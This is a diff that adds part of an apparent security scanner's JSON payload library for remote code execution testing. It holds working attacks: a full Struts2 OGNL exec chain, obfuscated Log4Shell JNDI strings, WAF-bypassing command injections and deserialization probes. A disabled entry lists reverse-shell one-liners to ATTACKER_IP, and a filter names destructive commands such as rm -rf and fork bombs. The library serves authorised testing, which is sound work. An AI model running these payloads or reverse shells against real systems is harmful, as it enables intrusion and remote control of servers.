+      "id": "RGN-RCE-EL-OGNL-001",
+      "name": "Expression Language — OGNL (Struts)",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "expression_language",
+      "subcategory": "ognl",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-917",
+        "crt_category": "rce_el",
+        "engine": "ognl"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header"],
+      "description": "Apache Struts OGNL injection. Struts uses `%{...}` OGNL syntax — the classic Struts2 RCE (CVE-2017-5638, CVE-2018-11776) chains use OGNL to reach `@java.lang.Runtime@getRuntime().exec()`.",
+      "input": [
+        "%{7*7}",
+        "%{(#a=@java.lang.Runtime@getRuntime().exec('id'))}",
+        "%{@java.lang.Runtime@getRuntime().exec('id')}",
+        "%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class)).(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear()).(#context.setMemberAccess(#dm)))).(#cmd='id').(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win'))).(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd})).(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true)).(#process=#p.start()).(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream())).(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "49",
+          "uid_gid_pattern_match",
+          "ognl_error",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "OgnlException",
+          "ognl."
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "math_eval": 0.5
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "OGNL in Struts2 — CVE-2017-5638 (Content-Type header), CVE-2018-11776 (namespace). The long payload is the standard full-chain. Short `%{7*7}` returns 49 as proof-of-eval. The full chain is long and often blocked by WAFs — consider specific CVE payloads from the source."
+    },
+
+    {
+      "id": "RGN-RCE-LOG4SHELL-001",
+      "name": "Log4Shell / JNDI Injection",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": false,
+      "category": "log4shell",
+      "subcategory": "jndi",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-917",
+        "crt_category": "rce_log4shell",
+        "engine": "log4j"
+      },
+      "field_type": ["header", "url_parameter", "form_input", "json_field"],
+      "description": "Log4Shell (CVE-2021-44228). Requires an external LDAP/RMI callback server to confirm — no visible response difference. DISABLED by default. Enable via cfg.rce.oast_domain + cfg.rce.allow_oast. Payloads must reference {{OAST_DOMAIN}} (substituted at runtime with the configured collaborator).",
+      "input": [
+        "${jndi:ldap://{{OAST_DOMAIN}}/a}",
+        "${jndi:rmi://{{OAST_DOMAIN}}/a}",
+        "${jndi:ldap://{{OAST_DOMAIN}}/${env:USER}}",
+        "${jndi:ldap://{{OAST_DOMAIN}}/Basic/Command/Base64/Y3VybCBodHRwOi8vZXhhbXBsZS5jb20=}",
+        "${${lower:j}ndi:${lower:l}dap://{{OAST_DOMAIN}}/a}",
+        "${${env:FOO:-j}ndi:${lower:l}${lower:d}a${lower:p}://{{OAST_DOMAIN}}/a}",
+        "${j${::-n}di:l${::-d}ap://{{OAST_DOMAIN}}/a}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "callback_received",
+          "dns_query_logged"
+        ],
+        "inconclusive_indicators": ["no_callback"],
+        "false_positive_patterns": [],
+        "confidence_weights": {
+          "callback": 1.0
+        },
+        "suggested_severity": "critical",
+        "requires_oast": true
+      },
+      "notes": "DISABLED by default. Requires OAST collaborator (Burp Collaborator, interact.sh, DNSBin) configured via cfg.rce.oast_domain. The verifier watches for DNS/LDAP callbacks to the collaborator. Payloads bypass WAF using ${lower:} and ${::-n} obfuscation — needed on many hardened servers. Test ALL headers (User-Agent, X-Forwarded-For, Referer, X-Api-Version) — Log4Shell fires in many different contexts depending on where the logging happens."
+    },
+
+    {
+      "id": "RGN-RCE-WAF-SPACE-001",
+      "name": "WAF Bypass — Space Substitution",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "waf_bypass",
+      "subcategory": "space",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Bypass space-blocking WAFs. Shell interprets ${IFS}, $IFS, %09 (tab), and comments as word separators. If plain `; sleep 5 ;` is blocked but `;${IFS}sleep${IFS}5;` works, WAF was filtering spaces.",
+      "input": [
+        ";${IFS}sleep${IFS}5${IFS};",
+        "|${IFS}sleep${IFS}5",
+        "$IFS",
+        ";sleep$IFS5;",
+        ";sleep%09 5;",
+        ";sleep%0A5;",
+        ";sleep%0B5;",
+        ";sleep%0C5;",
+        ";sleep%0D5;",
+        ";sleep%20 5;",
+        ";sle%65p 5;",
+        ";s\\\\leep 5;",
+        ";{sleep,5};",
+        ";$'\\x73'leep 5;",
+        ";/???p\\ 5;"
+      ],
+      "verification": {
+        "success_indicators": [
+          "time_delay_observed",
+          "nonce_reflected_verbatim"
+        ],
+        "inconclusive_indicators": ["small_delay"],
+        "false_positive_patterns": [
+          "invalid input",
+          "filtered",
+          "blocked",
+          "WAF"
+        ],
+        "confidence_weights": {
+          "timing_delay": 1.0,
+          "nonce_reflection": 1.0
+        },
+        "suggested_severity": "critical",
+        "timing": {
+          "delay_seconds": 5,
+          "threshold_seconds": 4.0,
+          "min_consistent_delay": 3.5,
+          "baseline_first": true
+        }
+      },
+      "notes": "Use when plain payloads return 403 or are silently stripped. ${IFS} is the most reliable space substitute — it's a built-in shell variable, always available. %09 (URL-encoded tab) works in URL contexts. If ${IFS} is blocked, try ${IFS%} or $'\\x20'. Combine with quote-breaking payloads if the WAF blocks BOTH space and quote."
+    },
+
+    {
+      "id": "RGN-RCE-WAF-QUOTE-001",
+      "name": "WAF Bypass — Quote Breaking",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "waf_bypass",
+      "subcategory": "quote",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Bypass quote-filtering WAFs. Shell accepts `c'a't` and `c\"a\"t` as `cat` — quote-stripping WAFs see different input. Also: `$@` and `$*` insert nothing when unquoted.",
+      "input": [
+        "; i'd ;",
+        "; 'i'd' ;",
+        "; i\"d ;",
+        "; \"i\"d ;",
+        "; w\\h\\o\\a\\m\\i ;",
+        "; who$@ami ;",
+        "; who$*ami ;",
+        "; who'a'mi ;",
+        "; wh'o'ami ;",
+        "; 's'leep 5 ;",
+        "; sle'ep' 5 ;",
+        "; ca't /etc/hostname ;"
+      ],
+      "verification": {
+        "success_indicators": [
+          "uid_gid_pattern_match",
+          "command_output_pattern_match",
+          "time_delay_observed"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "invalid input",
+          "filtered",
+          "blocked"
+        ],
+        "confidence_weights": {
+          "command_output_match": 1.0,
+          "timing_delay": 1.0
+        },
+        "suggested_severity": "critical",
+        "timing": {
+          "delay_seconds": 5,
+          "threshold_seconds": 4.0,
+          "min_consistent_delay": 3.5,
+          "baseline_first": true
+        }
+      },
+      "notes": "Quote-breaking works because the shell strips empty quotes. `i'd` → `id` (the `'d'` becomes `d` — wait, no: `i'd` is `i` + `d`, so the shell parses as `id`). Actually `i'd` → `id`. Correct. `who$@ami` → `$@` is empty, so `whoami`. `who$*ami` → same. These bypass WAFs that strip quotes because they see the payload with quotes intact, but the shell interprets without them."
+    },
+
+    {
+      "id": "RGN-RCE-WAF-OBFUSCATE-001",
+      "name": "WAF Bypass — Command Obfuscation",
+      "version": "1.0.0",
+      "tier": 1,
+      "enabled": true,
+      "category": "waf_bypass",
+      "subcategory": "obfuscation",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Command obfuscation via base64, wildcards, and escape sequences. Base64 is the most reliable — a WAF can't decode what it doesn't understand. Wildcards (<?>p) work in shells where globbing is enabled.",
+      "input": [
+        "; $(echo c2xlZXAgNQ== | base64 -d) ;",
+        "; `echo c2xlZXAgNQ== | base64 -d`",
+        "; echo c2xlZXAgNQ== | base64 -d | sh ;",
+        "; e\\\\cho VSLRCE ;",
+        "; ???p 5 ;",
+        "; /???/????p 5 ;",
+        "; /bin/sl\\\\eep 5 ;",
+        "; $(printf '\\x73\\x6c\\x65\\x65\\x70\\x20\\x35') ;",
+        "; $(printf '\\163\\154\\145\\145\\160\\040\\065') ;",
+        "; xxd -r -p <<< 736c6565702035 | sh ;"
+      ],
+      "verification": {
+        "success_indicators": [
+          "time_delay_observed",
+          "nonce_reflected_verbatim",
+          "command_output_pattern_match"
+        ],
+        "inconclusive_indicators": ["small_delay"],
+        "false_positive_patterns": [
+          "invalid input",
+          "filtered",
+          "blocked"
+        ],
+        "confidence_weights": {
+          "timing_delay": 1.0,
+          "nonce_reflection": 1.0,
+          "command_output_match": 1.0
+        },
+        "suggested_severity": "critical",
+        "timing": {
+          "delay_seconds": 5,
+          "threshold_seconds": 4.0,
+          "min_consistent_delay": 3.5,
+          "baseline_first": true
+        }
+      },
+      "notes": "Base64 decode is the most reliable WAF bypass — the payload's data (736c6565702035 = 'sleep 5') is opaque to regex-based WAFs. The `$(echo ... | base64 -d)` construct decodes AND executes. Requires base64 binary (present on most Linux distros, not always on minimal containers). Fallback: `printf '\\x73...'` which uses shell builtins only. `xxx?p` wildcards work when the shell expands globs — `/?i?/???p` finds `/bin/sleep` in some containers."
+    },
+
+    {
+      "id": "RGN-RCE-DESER-JAVA-001",
+      "name": "Java Deserialization — Detection Probe",
+      "version": "1.0.0",
+      "tier": 2,
+      "enabled": false,
+      "category": "deserialization",
+      "subcategory": "java",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-502",
+        "crt_category": "rce_deserialization",
+        "engine": "java"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Java deserialization detection. Disabled by default — deserialization exploits are one-shot and destructive. The detection probe sends a magic-byte-prefixed blob (0xAC 0xED 0x00 0x05) that triggers 'InvalidClassException' or 'StreamCorruptedException' — proving the endpoint deserializes Java objects. Actual exploitation requires a framework-specific chain (ysoserial) and is NOT in this library.",
+      "input": [
+        "\\xac\\xed\\x00\\x05\\x73\\x72\\x00\\x11\\x6a\\x61\\x76\\x61\\x2e\\x75\\x74\\x69\\x6c\\x2e\\x48\\x61\\x73\\x68\\x4d\\x61\\x70\\x05\\x07\\xda\\xc1\\xc3\\x16\\x60\\xd1\\x03\\x00\\x02\\x46\\x00\\x0a\\x6c\\x6f\\x61\\x64\\x46\\x61\\x63\\x74\\x6f\\x72\\x49\\x00\\x09\\x74\\x68\\x72\\x65\\x73\\x68\\x6f\\x6c\\x64\\x78\\x70",
+        "rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXNyADRvcmcuYXBhY2hlLmNvbW1vbnMuY29sbGVjdGlvbnMua2V5dmFsdWUuVGllZE1hcEVudHJ5",
+        "aced0005737d00000001001d6a6176612e726d692e7365727665722e52656d6f74654f626a"
+      ],
+      "verification": {
+        "success_indicators": [
+          "java_io_InvalidClassException",
+          "java_io_StreamCorruptedException",
+          "java_io_ObjectStreamClass",
+          "deser_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered"
+        ],
+        "confidence_weights": {
+          "deser_error": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "DISABLED by default. Actual exploitation requires ysoserial (framework-specific gadget chains) — the test payloads here only confirm the endpoint deserializes Java. Evidence: 'InvalidClassException' or 'StreamCorruptedException' in response. Some endpoints respond with the same error for any binary — check that it's specific to Java deser (not just binary handling)."
+    },
+
+    {
+      "id": "RGN-RCE-DESER-PHP-001",
+      "name": "PHP Deserialization — Detection Probe",
+      "version": "1.0.0",
+      "tier": 2,
+      "enabled": false,
+      "category": "deserialization",
+      "subcategory": "php",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-502",
+        "crt_category": "rce_deserialization",
+        "engine": "php"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "PHP unserialize() detection. Disabled by default. Sends a minimal PHP-serialized object — the response reveals whether unserialize() ran ('__PHP_Incomplete_Class' or a specific error). Actual exploitation requires a gadget chain from the target's framework — not in this library.",
+      "input": [
+        "a:1:{s:3:\"foo\";s:3:\"bar\";}",
+        "O:8:\"stdClass\":0:{}",
+        "O:8:\"stdClass\":1:{s:3:\"foo\";s:3:\"bar\";}",
+        "s:5:\"hello\";",
+        "a:1:{s:4:\"test\";O:8:\"stdClass\":0:{}}"
+      ],
+      "verification": {
+        "success_indicators": [
+          "__PHP_Incomplete_Class",
+          "unserialize",
+          "deser_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered"
+        ],
+        "confidence_weights": {
+          "deser_error": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "DISABLED by default. PHP unserialize() indicators: '__PHP_Incomplete_Class' (class not defined), 'unserialize()' error messages, or 'Notice: unserialize()'. Actual exploitation requires a gadget chain from an installed PHP library (Laravel, Symfony, Guzzle, etc.) — out of scope for this library. Detection here just confirms the entry point."
+    },
+
+    {
+      "id": "RGN-RCE-DESER-PY-001",
+      "name": "Python Deserialization — Detection Probe",
+      "version": "1.0.0",
+      "tier": 2,
+      "enabled": false,
+      "category": "deserialization",
+      "subcategory": "python",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-502",
+        "crt_category": "rce_deserialization",
+        "engine": "python"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Python pickle deserialization detection. Disabled by default. Sends a minimal pickle blob — 'pickle.loads' or 'UnpicklingError' in the response proves deserialization. Actual code exec requires constructing a __reduce__ payload — not in this library.",
+      "input": [
+        "\\x80\\x04\\x95\\x20\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x8c\\x03abc\\x94\\x8c\\x03def\\x94\\x86\\x94.",
+        "gASVHwAAAAAAAACMBXByaW50lIwFVmFsaGFsbGGUhI5ULg=="
+      ],
+      "verification": {
+        "success_indicators": [
+          "pickle_loads",
+          "UnpicklingError",
+          "__reduce__",
+          "deser_error"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [
+          "invalid input",
+          "not allowed",
+          "filtered"
+        ],
+        "confidence_weights": {
+          "deser_error": 1.0
+        },
+        "suggested_severity": "high"
+      },
+      "notes": "DISABLED by default. Python pickle deserialization is the highest-value target — pickle.loads has no sandbox and executes arbitrary Python via __reduce__. The detection payload here is a benign pickle that triggers error messages. Actual exploitation requires constructing a __reduce__ chain (os.system, subprocess.Popen) — out of scope for this library, but easy to build separately. Indicator: 'UnpicklingError' or 'pickle.loads' in error message."
+    },
+
+    {
+      "id": "RGN-RCE-REVERSE-001",
+      "name": "Reverse Shell — Disabled",
+      "version": "1.0.0",
+      "tier": 2,
+      "enabled": false,
+      "category": "reverse_shell",
+      "subcategory": "shell",
+      "classification": {
+        "family": "Remote Code Execution",
+        "cwe": "CWE-78",
+        "crt_category": "rce_shell_injection",
+        "os": "unix"
+      },
+      "field_type": ["url_parameter", "form_input", "json_field", "header", "cookie"],
+      "description": "Reverse shell payloads. NEVER enabled in this library — kept only as documentation of what NOT to run. Any payload that establishes an interactive shell violates most bug bounty program rules. Never enable cfg.rce.allow_destructive on a live target.",
+      "input": [
+        "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1",
+        "bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'",
+        "sh -i >& /dev/tcp/ATTACKER_IP/4444 0>&1",
+        "/bin/bash -c 'exec /bin/bash -i &>/dev/tcp/ATTACKER_IP/4444 <&1'",
+        "nc -e /bin/bash ATTACKER_IP 4444",
+        "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP 4444 >/tmp/f",
+        "socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:ATTACKER_IP:4444",
+        "python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"ATTACKER_IP\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/bash\",\"-i\"])'"
+      ],
+      "verification": {
+        "success_indicators": [
+          "callback_received"
+        ],
+        "inconclusive_indicators": [],
+        "false_positive_patterns": [],
+        "confidence_weights": {
+          "callback": 1.0
+        },
+        "suggested_severity": "critical"
+      },
+      "notes": "DISABLED. NEVER enable on a live target. These are reverse shells — establishing one gives you interactive command access and violates the terms of essentially every bug bounty program (they require demonstrations of impact, not persistent access). Kept only as documentation. If a program allows "proof of concept shell" (rare), coordinate with their team first."
+    }
+
+  ],
+  "global_assertions": {
+    "no_database_error_disclosure": true,
+    "no_stack_trace_disclosure": true,
+    "no_unhandled_exception": true,
+    "no_unexpected_state_change": true,
+    "no_sensitive_data_in_logs": true,
+    "no_reverse_shells": true,
+    "no_file_writes": true,
+    "no_user_modification": true,
+    "timing_and_reflection_only_by_default": true
+  },
+  "destructive_payload_filter": {
+    "note": "RCE payloads are inherently more dangerous than other stages. These patterns indicate payloads that would modify state, exfiltrate data, or establish persistent access. Stage 12 skips any payload matching these patterns unless cfg.rce.allow_destructive=true. The filter is broader than SQLi because RCE can literally execute any OS command.",
+    "patterns": [
+      "rm -rf",
+      "rm -r",
+      "rm /",
+      "rmdir",
+      "mkfs",
+      "dd if=/dev/",
+      "dd of=/",
+      "shutdown",
+      "reboot",
+      "halt",
+      "poweroff",
+      "kill -9",
+      "killall",
+      "pkill",
+      "chmod 777",
+      "chmod -R 777",
+      "chown ",
+      "useradd ",
+      "userdel ",
+      "usermod ",
+      "adduser ",
+      "deluser ",
+      "passwd ",
+      "nc -e",
+      "ncat -e",
+      "socat TCP:",
+      "socat - TCP:",
+      "bash -i",
+      "sh -i",
+      "python -c 'import pty",
+      "/dev/tcp/",
+      "/dev/udp/",
+      "curl http",
+      "curl -X",
+      "wget http",
+      "wget -q",
+      "rmtree(",
+      "format c:",
+      "del /f",
+      "rd /s",
+      ":(){:|:&}",
+      "> /dev/sd",
+      ">/dev/sd"
+    ],
+    "override_required": true
+  }
+}
